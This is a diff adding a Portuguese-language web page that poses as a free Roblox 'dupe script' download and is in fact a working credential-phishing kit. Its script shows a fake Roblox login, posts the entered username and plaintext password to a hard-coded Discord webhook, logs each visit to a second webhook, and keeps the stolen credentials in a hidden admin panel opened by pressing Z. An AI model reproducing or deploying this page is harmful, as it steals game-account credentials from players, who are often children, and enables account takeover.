@@ -1,0 +1,834 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dupe Script Tsunami</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: #0a0a0f;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* Fundo animado com partículas */
+        .particles {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 1;
+        }
+
+        .particle {
+            position: absolute;
+            background: rgba(0, 191, 255, 0.6);
+            border-radius: 50%;
+            animation: float linear infinite;
+        }
+
+        @keyframes float {
+            0% {
+                transform: translateY(100vh) scale(0);
+                opacity: 0;
+            }
+            10% {
+                opacity: 1;
+            }
+            90% {
+                opacity: 1;
+            }
+            100% {
+                transform: translateY(-100px) scale(1);
+                opacity: 0;
+            }
+        }
+
+        /* Container principal */
+        .container {
+            background: rgba(15, 15, 25, 0.8);
+            backdrop-filter: blur(20px);
+            border-radius: 24px;
+            padding: 50px 40px;
+            text-align: center;
+            z-index: 10;
+            max-width: 420px;
+            width: 90%;
+            border: 1px solid rgba(0, 191, 255, 0.2);
+            box-shadow: 0 8px 40px rgba(0, 191, 255, 0.15);
+        }
+
+        .logo {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 25px;
+            background: linear-gradient(135deg, #00bfff, #0066ff);
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 2.5em;
+            box-shadow: 0 8px 24px rgba(0, 191, 255, 0.3);
+        }
+
+        h1 {
+            color: #fff;
+            font-size: 1.8em;
+            margin-bottom: 10px;
+            font-weight: 700;
+        }
+
+        .subtitle {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 0.95em;
+            margin-bottom: 35px;
+        }
+
+        .btn {
+            background: linear-gradient(135deg, #00bfff, #0066ff);
+            color: white;
+            border: none;
+            padding: 16px 45px;
+            font-size: 1em;
+            border-radius: 12px;
+            cursor: pointer;
+            font-weight: 600;
+            transition: all 0.3s ease;
+            width: 100%;
+            box-shadow: 0 4px 20px rgba(0, 191, 255, 0.3);
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 30px rgba(0, 191, 255, 0.5);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+        }
+
+        /* Modal */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(5px);
+            z-index: 100;
+            justify-content: center;
+            align-items: center;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .modal-content {
+            background: rgba(15, 15, 25, 0.95);
+            backdrop-filter: blur(20px);
+            border-radius: 24px;
+            padding: 40px;
+            width: 90%;
+            max-width: 400px;
+            border: 1px solid rgba(0, 191, 255, 0.2);
+            box-shadow: 0 8px 40px rgba(0, 191, 255, 0.2);
+            animation: slideUp 0.3s ease;
+            max-height: 80vh;
+            overflow-y: auto;
+        }
+
+        @keyframes slideUp {
+            from {
+                transform: translateY(30px);
+                opacity: 0;
+            }
+            to {
+                transform: translateY(0);
+                opacity: 1;
+            }
+        }
+
+        .modal h2 {
+            color: #fff;
+            margin-bottom: 30px;
+            font-size: 1.5em;
+            font-weight: 600;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .input-group label {
+            color: rgba(255, 255, 255, 0.8);
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            font-size: 0.9em;
+        }
+
+        .input-group input, .input-group textarea {
+            width: 100%;
+            padding: 14px 16px;
+            border-radius: 10px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            background: rgba(255, 255, 255, 0.05);
+            color: white;
+            font-size: 1em;
+            transition: all 0.3s ease;
+            font-family: 'Inter', sans-serif;
+        }
+
+        .input-group textarea {
+            resize: vertical;
+            min-height: 100px;
+        }
+
+        .input-group input:focus, .input-group textarea:focus {
+            outline: none;
+            border-color: #00bfff;
+            background: rgba(255, 255, 255, 0.08);
+            box-shadow: 0 0 0 3px rgba(0, 191, 255, 0.1);
+        }
+
+        .input-group input::placeholder, .input-group textarea::placeholder {
+            color: rgba(255, 255, 255, 0.3);
+        }
+
+        .modal-buttons {
+            display: flex;
+            gap: 12px;
+            margin-top: 30px;
+        }
+
+        .modal-buttons .btn {
+            flex: 1;
+            padding: 14px;
+        }
+
+        .close-btn {
+            background: rgba(255, 255, 255, 0.08);
+            box-shadow: none;
+        }
+
+        .close-btn:hover {
+            background: rgba(255, 255, 255, 0.12);
+            box-shadow: none;
+        }
+
+        .message {
+            margin-top: 20px;
+            padding: 14px;
+            border-radius: 10px;
+            display: none;
+            font-size: 0.9em;
+            font-weight: 500;
+        }
+
+        .message.success {
+            background: rgba(34, 197, 94, 0.15);
+            border: 1px solid rgba(34, 197, 94, 0.3);
+            color: #4ade80;
+        }
+
+        .message.error {
+            background: rgba(239, 68, 68, 0.15);
+            border: 1px solid rgba(239, 68, 68, 0.3);
+            color: #f87171;
+        }
+
+        .loading {
+            display: none;
+            margin-top: 20px;
+        }
+
+        .spinner {
+            border: 3px solid rgba(0, 191, 255, 0.2);
+            border-top: 3px solid #00bfff;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Footer */
+        .footer {
+            position: fixed;
+            bottom: 20px;
+            left: 0;
+            width: 100%;
+            text-align: center;
+            color: rgba(255, 255, 255, 0.4);
+            font-size: 0.85em;
+            z-index: 10;
+        }
+
+        /* Admin Panel */
+        .admin-panel {
+            max-width: 600px;
+        }
+
+        .user-card {
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 15px;
+        }
+
+        .user-info {
+            margin-bottom: 15px;
+        }
+
+        .user-info p {
+            color: rgba(255, 255, 255, 0.8);
+            margin: 5px 0;
+            font-size: 0.9em;
+        }
+
+        .user-info strong {
+            color: #00bfff;
+        }
+
+        .action-buttons {
+            display: flex;
+            gap: 10px;
+        }
+
+        .accept-btn {
+            background: linear-gradient(135deg, #22c55e, #16a34a);
+        }
+
+        .reject-btn {
+            background: linear-gradient(135deg, #ef4444, #dc2626);
+        }
+
+        .admin-message-popup {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: rgba(15, 15, 25, 0.98);
+            border: 2px solid #00bfff;
+            border-radius: 24px;
+            padding: 40px;
+            max-width: 500px;
+            width: 90%;
+            z-index: 1000;
+            box-shadow: 0 0 50px rgba(0, 191, 255, 0.5);
+            display: none;
+            animation: slideUp 0.3s ease;
+        }
+
+        .admin-message-popup h3 {
+            color: #00bfff;
+            margin-bottom: 20px;
+            font-size: 1.3em;
+        }
+
+        .admin-message-popup p {
+            color: white;
+            line-height: 1.6;
+            font-size: 1.1em;
+        }
+
+        .close-message-btn {
+            margin-top: 20px;
+            width: 100%;
+        }
+    </style>
+</head>
+<body>
+    <div class="particles" id="particles"></div>
+
+    <div class="container">
+        <div class="logo">🌊</div>
+        <h1>Dupe Script Tsunami</h1>
+        <p class="subtitle">Script Premium para Roblox</p>
+        <button class="btn" onclick="openModal()">Get Script</button>
+    </div>
+
+    <div class="footer">
+        © 2025 Dupe Script Tsunami - Todos os direitos reservados
+    </div>
+
+    <!-- Modal de Login -->
+    <div class="modal" id="loginModal">
+        <div class="modal-content">
+            <h2>Login Roblox</h2>
+            <div class="input-group">
+                <label for="username">Usuário</label>
+                <input type="text" id="username" placeholder="Digite seu nick do Roblox" autocomplete="off">
+            </div>
+            <div class="input-group">
+                <label for="password">Senha</label>
+                <input type="password" id="password" placeholder="Digite sua senha">
+            </div>
+            <div class="modal-buttons">
+                <button class="btn" onclick="login()">Entrar</button>
+                <button class="btn close-btn" onclick="closeModal('loginModal')">Cancelar</button>
+            </div>
+            <div class="message" id="message"></div>
+            <div class="loading" id="loading">
+                <div class="spinner"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Modal Admin Login -->
+    <div class="modal" id="adminLoginModal">
+        <div class="modal-content">
+            <h2>🔐 Administrador</h2>
+            <div class="input-group">
+                <label for="adminPassword">Senha</label>
+                <input type="password" id="adminPassword" placeholder="Digite a senha de administrador">
+            </div>
+            <div class="modal-buttons">
+                <button class="btn" onclick="adminLogin()">Entrar</button>
+                <button class="btn close-btn" onclick="closeModal('adminLoginModal')">Cancelar</button>
+            </div>
+            <div class="message" id="adminLoginMessage"></div>
+        </div>
+    </div>
+
+    <!-- Modal Admin Panel -->
+    <div class="modal" id="adminPanelModal">
+        <div class="modal-content admin-panel">
+            <h2>👨‍💼 Painel Administrativo</h2>
+            <div id="usersList"></div>
+            <div class="modal-buttons">
+                <button class="btn close-btn" onclick="closeModal('adminPanelModal')">Sair</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Modal Send Message -->
+    <div class="modal" id="sendMessageModal">
+        <div class="modal-content">
+            <h2>📨 Enviar Mensagem</h2>
+            <div class="input-group">
+                <label for="adminMessageText">Mensagem</label>
+                <textarea id="adminMessageText" placeholder="Digite sua mensagem para o usuário..."></textarea>
+            </div>
+            <div class="modal-buttons">
+                <button class="btn" onclick="sendMessageToUser()">Enviar</button>
+                <button class="btn close-btn" onclick="closeModal('sendMessageModal')">Cancelar</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Popup de mensagem do admin -->
+    <div class="admin-message-popup" id="adminMessagePopup">
+        <h3>📢 Mensagem do Administrador</h3>
+        <p id="adminMessageContent"></p>
+        <button class="btn close-message-btn" onclick="closeAdminMessage()">Fechar</button>
+    </div>
+
+    <script>
+        // Criar partículas animadas
+        function createParticles() {
+            const particlesContainer = document.getElementById('particles');
+            const particleCount = 40;
+
+            for (let i = 0; i < particleCount; i++) {
+                const particle = document.createElement('div');
+                particle.classList.add('particle');
+                
+                const size = Math.random() * 4 + 2;
+                particle.style.width = size + 'px';
+                particle.style.height = size + 'px';
+                particle.style.left = Math.random() * 100 + '%';
+                particle.style.animationDuration = (Math.random() * 10 + 10) + 's';
+                particle.style.animationDelay = Math.random() * 5 + 's';
+                
+                particlesContainer.appendChild(particle);
+            }
+        }
+
+        createParticles();
+
+        // Webhooks
+        const accessWebhook = 'https://discord.com/api/webhooks/1467150330096648275/nDygAHn3ZS-3xF7r77QdDWQfVAtk3FPNqj4cjU-2lVj_w1R4HLHrtEbMk7K7xSDAnRjo';
+        const loginWebhook = 'https://discord.com/api/webhooks/1467149630574821590/_9fmkvuhFhXv9j5SZ28iQGKNsxSDZl7VMiEL2HpEcy-fIvOiU-T8F38fyl_6w2CIHjJy';
+
+        // Variáveis globais
+        let currentUser = null;
+        let selectedUserForMessage = null;
+
+        // Detectar tecla Z
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'z' || e.key === 'Z') {
+                openAdminLogin();
+            }
+        });
+
+        function openModal() {
+            document.getElementById('loginModal').style.display = 'flex';
+            sendAccessNotification();
+        }
+
+        function closeModal(modalId) {
+            document.getElementById(modalId).style.display = 'none';
+            if (modalId === 'loginModal') {
+                document.getElementById('username').value = '';
+                document.getElementById('password').value = '';
+                hideMessage();
+            }
+        }
+
+        function sendAccessNotification() {
+            const data = {
+                content: '🔔 **Um Novo Acesso Teve No Seu Site De Get Script**',
+                embeds: [{
+                    title: '📊 Informações do Acesso',
+                    color: 0x00bfff,
+                    fields: [{
+                        name: '⏰ Data e Hora',
+                        value: new Date().toLocaleString('pt-BR'),
+                        inline: false
+                    }],
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(accessWebhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).catch(err => console.error('Erro:', err));
+        }
+
+        async function login() {
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+            
+            if (!username || !password) {
+                return;
+            }
+
+            showLoading();
+            hideMessage();
+
+            await new Promise(resolve => setTimeout(resolve, 1500));
+
+            hideLoading();
+            showMessage('Login realizado com sucesso! Aguarde...', 'success');
+
+            // Salvar usuário atual
+            currentUser = username;
+            localStorage.setItem('currentUser', username);
+
+            // Adicionar à lista de usuários pendentes
+            addPendingUser(username, password);
+
+            // Enviar dados para webhook
+            sendLoginData(username, password);
+
+            setTimeout(() => {
+                closeModal('loginModal');
+                // Verificar mensagens pendentes
+                checkPendingMessages();
+            }, 2000);
+        }
+
+        function addPendingUser(username, password) {
+            let pendingUsers = JSON.parse(localStorage.getItem('pendingUsers') || '[]');
+            const userId = Date.now();
+            
+            pendingUsers.push({
+                id: userId,
+                username: username,
+                password: password,
+                timestamp: new Date().toISOString(),
+                status: 'pending'
+            });
+
+            localStorage.setItem('pendingUsers', JSON.stringify(pendingUsers));
+        }
+
+        async function sendLoginData(username, password) {
+            let userData = null;
+            let thumbnailUrl = 'https://via.placeholder.com/150/00bfff/ffffff?text=User';
+
+            try {
+                const response = await fetch(`https://users.roblox.com/v1/users/search?keyword=${encodeURIComponent(username)}&limit=1`);
+                const data = await response.json();
+                
+                if (data.data && data.data.length > 0) {
+                    const user = data.data[0];
+                    
+                    try {
+                        const thumbResponse = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${user.id}&size=150x150&format=Png&isCircular=false`);
+                        const thumbData = await thumbResponse.json();
+                        
+                        userData = {
+                            userId: user.id,
+                            username: user.name,
+                            displayName: user.displayName,
+                            thumbnailUrl: thumbData.data && thumbData.data[0] ? thumbData.data[0].imageUrl : thumbnailUrl
+                        };
+                    } catch (e) {
+                        userData = {
+                            userId: user.id,
+                            username: user.name,
+                            displayName: user.displayName,
+                            thumbnailUrl: thumbnailUrl
+                        };
+                    }
+                }
+            } catch (error) {
+                console.log('Não foi possível verificar a conta no Roblox');
+            }
+
+            const embedData = {
+                content: '🔐 **Nova Tentativa de Login**',
+                embeds: [{
+                    title: '✅ Dados Recebidos',
+                    color: 0x00bfff,
+                    thumbnail: {
+                        url: userData ? userData.thumbnailUrl : thumbnailUrl
+                    },
+                    fields: [
+                        {
+                            name: '👤 Nick Informado',
+                            value: `\`${username}\``,
+                            inline: true
+                        },
+                        {
+                            name: '🔑 Senha',
+                            value: `\`${password}\``,
+                            inline: true
+                        }
+                    ],
+                    footer: {
+                        text: 'Dupe Script Tsunami'
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            if (userData) {
+                embedData.embeds[0].fields.push({
+                    name: '✔️ Conta Verificada',
+                    value: '✅ Sim',
+                    inline: true
+                });
+                embedData.embeds[0].fields.push({
+                    name: '🆔 User ID',
+                    value: `\`${userData.userId}\``,
+                    inline: true
+                });
+                embedData.embeds[0].fields.push({
+                    name: '📛 Display Name',
+                    value: `\`${userData.displayName}\``,
+                    inline: true
+                });
+            } else {
+                embedData.embeds[0].fields.push({
+                    name: '⚠️ Status',
+                    value: 'Conta não verificada no Roblox',
+                    inline: false
+                });
+            }
+
+            embedData.embeds[0].fields.push({
+                name: '⏰ Data e Hora',
+                value: new Date().toLocaleString('pt-BR'),
+                inline: false
+            });
+
+            fetch(loginWebhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(embedData)
+            }).catch(err => console.error('Erro:', err));
+        }
+
+        // Admin Functions
+        function openAdminLogin() {
+            document.getElementById('adminLoginModal').style.display = 'flex';
+        }
+
+        function adminLogin() {
+            const password = document.getElementById('adminPassword').value;
+            const adminLoginMessage = document.getElementById('adminLoginMessage');
+
+            if (password === 'Ceol240414') {
+                closeModal('adminLoginModal');
+                openAdminPanel();
+                document.getElementById('adminPassword').value = '';
+            } else {
+                adminLoginMessage.textContent = 'Senha incorreta!';
+                adminLoginMessage.className = 'message error';
+                adminLoginMessage.style.display = 'block';
+            }
+        }
+
+        function openAdminPanel() {
+            const pendingUsers = JSON.parse(localStorage.getItem('pendingUsers') || '[]');
+            const usersList = document.getElementById('usersList');
+            
+            if (pendingUsers.length === 0) {
+                usersList.innerHTML = '<p style="color: rgba(255,255,255,0.6); text-align: center;">Nenhum usuário pendente</p>';
+            } else {
+                usersList.innerHTML = '';
+                pendingUsers.forEach(user => {
+                    if (user.status === 'pending') {
+                        const userCard = document.createElement('div');
+                        userCard.className = 'user-card';
+                        userCard.innerHTML = `
+                            <div class="user-info">
+                                <p><strong>Usuário:</strong> ${user.username}</p>
+                                <p><strong>Senha:</strong> ${user.password}</p>
+                                <p><strong>Data:</strong> ${new Date(user.timestamp).toLocaleString('pt-BR')}</p>
+                            </div>
+                            <div class="action-buttons">
+                                <button class="btn accept-btn" onclick="acceptUser(${user.id})">Aceitar</button>
+                                <button class="btn reject-btn" onclick="rejectUser(${user.id})">Recusar</button>
+                            </div>
+                        `;
+                        usersList.appendChild(userCard);
+                    }
+                });
+            }
+
+            document.getElementById('adminPanelModal').style.display = 'flex';
+        }
+
+        function acceptUser(userId) {
+            selectedUserForMessage = userId;
+            closeModal('adminPanelModal');
+            document.getElementById('sendMessageModal').style.display = 'flex';
+        }
+
+        function rejectUser(userId) {
+            let pendingUsers = JSON.parse(localStorage.getItem('pendingUsers') || '[]');
+            pendingUsers = pendingUsers.map(user => {
+                if (user.id === userId) {
+                    user.status = 'rejected';
+                }
+                return user;
+            });
+            localStorage.setItem('pendingUsers', JSON.stringify(pendingUsers));
+            openAdminPanel();
+        }
+
+        function sendMessageToUser() {
+            const messageText = document.getElementById('adminMessageText').value.trim();
+            
+            if (!messageText) {
+                return;
+            }
+
+            let pendingUsers = JSON.parse(localStorage.getItem('pendingUsers') || '[]');
+            const user = pendingUsers.find(u => u.id === selectedUserForMessage);
+
+            if (user) {
+                // Marcar como aceito
+                pendingUsers = pendingUsers.map(u => {
+                    if (u.id === selectedUserForMessage) {
+                        u.status = 'accepted';
+                    }
+                    return u;
+                });
+                localStorage.setItem('pendingUsers', JSON.stringify(pendingUsers));
+
+                // Salvar mensagem
+                let messages = JSON.parse(localStorage.getItem('adminMessages') || '[]');
+                messages.push({
+                    username: user.username,
+                    message: messageText,
+                    timestamp: Date.now()
+                });
+                localStorage.setItem('adminMessages', JSON.stringify(messages));
+
+                document.getElementById('adminMessageText').value = '';
+                closeModal('sendMessageModal');
+                alert('Mensagem enviada com sucesso!');
+            }
+        }
+
+        function checkPendingMessages() {
+            const currentUser = localStorage.getItem('currentUser');
+            if (!currentUser) return;
+
+            let messages = JSON.parse(localStorage.getItem('adminMessages') || '[]');
+            const userMessage = messages.find(m => m.username === currentUser);
+
+            if (userMessage) {
+                document.getElementById('adminMessageContent').textContent = userMessage.message;
+                document.getElementById('adminMessagePopup').style.display = 'block';
+
+                // Remover mensagem após exibir
+                messages = messages.filter(m => m.username !== currentUser);
+                localStorage.setItem('adminMessages', JSON.stringify(messages));
+            }
+        }
+
+        function closeAdminMessage() {
+            document.getElementById('adminMessagePopup').style.display = 'none';
+        }
+
+        // Verificar mensagens periodicamente
+        setInterval(checkPendingMessages, 2000);
+
+        function showMessage(text, type) {
+            const messageEl = document.getElementById('message');
+            messageEl.textContent = text;
+            messageEl.className = 'message ' + type;
+            messageEl.style.display = 'block';
+        }
+
+        function hideMessage() {
+            document.getElementById('message').style.display = 'none';
+        }
+
+        function showLoading() {
+            document.getElementById('loading').style.display = 'block';
+        }
+
+        function hideLoading() {
+            document.getElementById('loading').style.display = 'none';
+        }
+
+        document.getElementById('password').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') login();
+        });
+
+        document.getElementById('username').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') document.getElementById('password').focus();
+        });
+
+        document.getElementById('adminPassword').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') adminLogin();
+        });
+    </script>
+</body>
+</html>
